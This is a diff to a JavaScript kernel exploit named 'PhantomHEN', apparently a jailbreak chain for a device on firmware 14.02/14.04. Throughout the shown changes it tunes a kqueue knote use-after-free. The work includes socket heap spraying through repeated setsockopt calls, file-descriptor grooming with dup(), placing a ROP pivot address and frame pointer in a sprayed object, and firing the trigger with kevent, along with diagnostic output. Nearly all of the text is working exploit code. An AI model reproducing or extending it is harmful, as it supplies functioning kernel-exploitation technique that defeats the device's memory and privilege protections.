@@ -43,13 +43,13 @@ const GADGETS = {
 const HOST = { page: 0x130000, free: 0x130730, last: 0x131000 };
 
 const TUNE = {
-  sprays: 126,
+  sprays: 256,
   object: 104,
   window: 0x4000,
   entries: 420,
   stride: 0x90,
-  seed: 45,
-  spare: 8,
+  seed: 80,
+  spare: 32,
   units: 15,
   batch: 60,
   ceiling: 63,
@@ -299,7 +299,7 @@ function shooter(gad) {
     g: gad, fired: 0, sprayed: 0, devs: [], queues: [],
     sockaddr: alloc(16),
   };
-  const bs = [16, 2, 0x04, 0xD2, 0x0a, 0, 0, 1];
+  const bs = [16, 2, 0, 0, 0x7f, 0, 0, 1];
   for (let i = 0; i < bs.length; i++) s.sockaddr.u8[i] = bs[i];
 
   s.hold = function (path) {
@@ -425,16 +425,6 @@ function shooter(gad) {
 
     const body = alloc(TUNE.object);
     wipe(body, TUNE.object);
-    /* 104 bytes is 13 x 8, so ip6r_len=12 and a type-0 header needs
-       ip6r_segleft = len / 2 = 6. segleft=0 gets EINVAL. */
-    body.u8[1] = 12;
-    body.u8[3] = 6;
-
-    const spares = [];
-    for (let i = 0; i < TUNE.spare; i++) {
-      const d = sc(S.dup, pipeR).i32;
-      if (d >= 0) { spares.push(d); this.devs.push(d); }
-    }
     pokeAt(body, 0x38, this.g.pivot);
     pokeAt(body, 0x58, frame.at);
 
@@ -446,22 +436,24 @@ function shooter(gad) {
     pokeAt(req, 24, body.at);
     req.dv.setUint32(32, TUNE.object, true);
 
+    const groomed = [];
     const want = TUNE.seed;
     for (let i = 0; i < want; i++) {
       const d = sc(S.dup, pipeR).i32;
       if (d < 0) break;
       this.devs.push(d);
+      groomed.push(d);
       STATE.clones++;
     }
 
     const socks = [];
     for (let i = 0; i < TUNE.sprays; i++) {
-      const fd = sc(S.socket, 28, 2, 0).i32;
+      const fd = sc(S.socket, 2, 2, 0).i32;
       if (fd < 0) break;
       socks.push(fd);
     }
     if (socks.length) {
-      const sopt = sc(S.setsockopt, socks[0], 41, 51, body.at, TUNE.object).i32;
+      const sopt = sc(S.setsockopt, socks[0], 17, 128, req.at, 40).i32;
       STATE.take.sopt = sopt;
       STATE.take.soptErrno = host().errno();
       say("    setsockopt probe rv=" + sopt + " errno=" + STATE.take.soptErrno);
@@ -475,69 +467,74 @@ function shooter(gad) {
       for (let n = TUNE.sprays; n >= 8; n = Math.floor(n * 3 / 4)) {
         try {
           const probeCalls = [];
-          for (let i = 0; i < n; i++) probeCalls.push([stub, [0, 41, 51, body.at, TUNE.object]]);
+          for (let i = 0; i < n; i++) probeCalls.push([stub, [0, 17, 128, req.at, 40]]);
           hh.prepareMany(probeCalls);
           STATE.batch = n; break;
         } catch (e) { }
       }
       say("    rop stack takes " + STATE.batch + " calls per entry");
     }
-    const batch = (hh.prepareMany && hh.runPrepared && stub) ? (STATE.batch || 0) : 0;
+    /* pipe route on 14.04: batch gaps let the hole fill between dispatches,
+   so the verified sequence is strictly sequential. */
+    const batch = _is1404 ? 0 : ((hh.prepareMany && hh.runPrepared && stub) ? (STATE.batch || 0) : 0);
     const fertig = [];
     if (batch) {
       const calls = [];
-      for (let i = 0; i < socks.length; i++) calls.push([stub, [socks[i], 41, 51, body.at, TUNE.object]]);
+      for (let i = 0; i < socks.length; i++) calls.push([stub, [socks[i], 17, 128, req.at, 40]]);
       for (let i = 0; i < calls.length; i += batch) {
         fertig.push(hh.prepareMany(calls.slice(i, i + batch)));
       }
       hh.runPrepared(hh.prepareMany([[stubFor(S.getuid), []]]));
     }
 
-    /* Free the whole pipe, not a shared dup: closing only doomed leaves
-       pipeR and the seed/spare dups holding the file, so the knote survives. */
-    for (let i = 0; i < this.devs.length; i++) {
-      try { sc(S.close, this.devs[i]); } catch (eCl) { }
-    }
-    this.devs.length = 0;
-    try { sc(S.close, doomed); } catch (eDm) { }
+    /* Close ONLY the dup the knote sits on. pipeR/pipeW and every seed dup
+       stay open: the pipe file must survive so the spare dups below can
+       refill the freed fd number and fget() can reach the stale knote. */
+    const closedFd = doomed;
+    say("    [take] step 5: close(" + closedFd + ") -- armed dup, knote left dangling");
+    sc(S.close, closedFd);
+    this.devs = this.devs.filter(function (fd) { return fd !== closedFd; });
 
     const t0 = (typeof performance !== "undefined") ? performance.now() : Date.now();
     if (batch) {
       for (let i = 0; i < fertig.length; i++) hh.runPrepared(fertig[i]);
     } else {
-      for (let i = 0; i < socks.length; i++) sc(S.setsockopt, socks[i], 41, 51, body.at, TUNE.object);
+      for (let i = 0; i < socks.length; i++) sc(S.setsockopt, socks[i], 17, 128, req.at, 40);
     }
     const t1 = (typeof performance !== "undefined") ? performance.now() : Date.now();
     this.window = t1 - t0;
     this.batched = batch;
     this.sprayed = socks.length;
-    /* A/B the fd-number refill. Without a live file at the closed watched
-       number the second kevent cannot reach the stale knote (EBADF, -1); with
-       a dup() back into that number it can. Odd attempts refill, even attempts
-       do not, so one run reports both shapes. */
-    const doRefill = (unit % 2) === 1;
+    /* Refill the freed fd number before the second arm. dup(pipeR) is any
+       valid file; fget() only needs the number to resolve. */
     let refilled = -1;
-    if (doRefill) {
-      for (let i = 0; i < TUNE.spare; i++) {
-        const d = sc(S.dup, pipeR).i32;
-        if (d < 0) break;
-        if (i === 0) refilled = d;
-        this.devs.push(d);
-      }
-      say("    [take] step 5: refill watched fd=" + refilled
-          + " (watched was " + doomed + ")");
-    } else {
-      say("    [take] step 5: no refill (watched fd " + doomed + " left closed)");
+    for (let i = 0; i < TUNE.spare; i++) {
+      const d = sc(S.dup, pipeR).i32;
+      if (d < 0) break;
+      if (i === 0) refilled = d;
+      this.devs.push(d);
+      groomed.push(d);
     }
+    say("    [take] step 5: refill " + TUNE.spare + " dup(pipeR), watched was "
+        + doomed + ", got " + refilled);
     STATE.take.refill = refilled;
-    /* Probe before the spare dups: the first spare would otherwise reuse the
-       closed doomed fd and make arm() look healthy again. */
+    say("    [take] step 6: kevent trigger (EV_ADD filt=EVFILT_READ ident="
+        + doomed + ") ...");
     const r = arm();
     STATE.take.r = r;
     STATE.take.sprayed = this.sprayed;
     STATE.take.window = this.window;
     STATE.take.batched = this.batched;
+    say("    [take] step 6: trigger rv=" + r + "  "
+        + (r === -1 ? "(EBADF/processed)" : "(fd still valid?)"));
     for (let i = 0; i < socks.length; i++) sc(S.close, socks[i]);
+    /* The knote UAF has fired (or missed) already. Release the inert dup
+       pressure; keep pipeR/pipeW/kqueue for teardown. */
+    if (groomed.length) {
+      for (let i = 0; i < groomed.length; i++) sc(S.close, groomed[i]);
+      this.devs = this.devs.filter(function (fd) { return groomed.indexOf(fd) < 0; });
+      say("    released " + groomed.length + " grooming dups (pipeR/pipeW/kqueue kept)");
+    }
     say("    window " + this.window.toFixed(2) + " ms for " + socks.length
         + " setsockopt in " + (this.batched ? fertig.length : socks.length) + " entries");
     return r;
@@ -973,7 +970,7 @@ export function probeHen(ctx) {
 
   const socks = [];
   for (let i = 0; i < TUNE.sprays; i++) {
-    const fd = sc(S.socket, 28, 2, 0).i32;
+    const fd = sc(S.socket, 2, 2, 0).i32;
     if (fd < 0) break;
     socks.push(fd);
   }
@@ -994,7 +991,7 @@ export function probeHen(ctx) {
     let t0, t1;
     if (nb) {
       const calls = [];
-      for (let i = 0; i < socks.length; i++) calls.push([stub, [socks[i], 41, 51, body.at, TUNE.object]]);
+      for (let i = 0; i < socks.length; i++) calls.push([stub, [socks[i], 17, 128, req.at, 40]]);
       const fertig = [];
       for (let i = 0; i < calls.length; i += nb) {
         try { fertig.push(host().prepareMany(calls.slice(i, i + nb))); }
@@ -1010,7 +1007,7 @@ export function probeHen(ctx) {
     }
     if (out.window === undefined) {
       t0 = (typeof performance !== "undefined") ? performance.now() : Date.now();
-      for (let i = 0; i < socks.length; i++) sc(S.setsockopt, socks[i], 41, 51, body.at, TUNE.object);
+      for (let i = 0; i < socks.length; i++) sc(S.setsockopt, socks[i], 17, 128, req.at, 40);
       t1 = (typeof performance !== "undefined") ? performance.now() : Date.now();
       out.window = (t1 - t0).toFixed(1) + " ms, one entry each (no batching)";
     }
@@ -1051,7 +1048,7 @@ async function attempt(ctx, opts) {
   _is1404 = is1404; 
   STATE.fw = is1404 ? "14.04" : (is1402 ? "14.02" : "unknown");
   if (is1404) {
-    say("PhantomHEN KERNEL [pipe-3] (pipe/kqueue): FW 14.04 path — data-offsets from yxbxO@0c44032, .text patches VERIFIED against kernel-14.04.bin sha256:02a24fef");
+    say("PhantomHEN KERNEL [pipe-4] (pipe/kqueue): FW 14.04 path — data-offsets from yxbxO@0c44032, .text patches VERIFIED against kernel-14.04.bin sha256:02a24fef");
     Object.assign(K, K_1404);
   } else if (is1402) {
     say("PhantomHEN KERNEL (pipe/kqueue): HEN184 FW 14.02; clean-kernel 15-site byte guard");
@@ -1834,7 +1831,7 @@ function diagSummary() {
   const t = STATE.take || {};
   say("");
   say("================ DIAG SUMMARY ================");
-  say("build=33 pipe=3 module=summary33");
+  say("build=34 pipe=4 module=summary34");
   say("fw=" + (STATE.fw || "?") + " hen=" + (STATE.hen || "?"));
   say("stubs=" + (STATE.stubsOk ? "OK" : "FAIL")
       + " pin=" + (STATE.pin || "FAIL")
